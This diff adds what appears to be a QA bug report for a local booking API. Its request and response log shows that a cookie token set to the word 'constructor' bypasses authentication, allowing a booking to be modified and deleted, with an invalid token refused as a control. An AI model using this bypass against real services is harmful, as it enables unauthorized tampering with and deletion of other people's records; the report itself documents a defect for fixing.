@@ -1,0 +1,32 @@
+# BUG-API-01 | http://localhost:3001 | 2026-12-25T12:09:43.210Z
+
+## Create a booking
+> POST /booking
+> {"firstname":"Asha","lastname":"QA69559a185e","totalprice":150,"depositpaid":true,"bookingdates":{"checkin":"2027-03-10","checkout":"2027-03-15"},"additionalneeds":"Breakfast"}
+< HTTP 200 OK
+< {"bookingid":128,"booking":{"firstname":"Asha","lastname":"QA69559a185e","totalprice":150,"depositpaid":true,"bookingdates":{"checkin":"2027-03-10","checkout":"2027-03-15"},"additionalneeds":"Breakfast"}}
+
+## Control: an invalid token is refused
+> PATCH /booking/128
+> Cookie: token=invalid
+> {"firstname":"Control"}
+< HTTP 403 Forbidden
+< Forbidden
+
+## The word "constructor" is accepted as a token
+> PATCH /booking/128
+> Cookie: token=constructor
+> {"firstname":"Bypassed"}
+< HTTP 200 OK
+< {"firstname":"Bypassed","lastname":"QA69559a185e","totalprice":150,"depositpaid":true,"bookingdates":{"checkin":"2027-03-10","checkout":"2027-03-15"},"additionalneeds":"Breakfast"}
+
+## It can also delete the booking
+> DELETE /booking/128
+> Cookie: token=constructor
+< HTTP 201 Created
+< Created
+
+## The booking is gone
+> GET /booking/128
+< HTTP 404 Not Found
+< Not Found
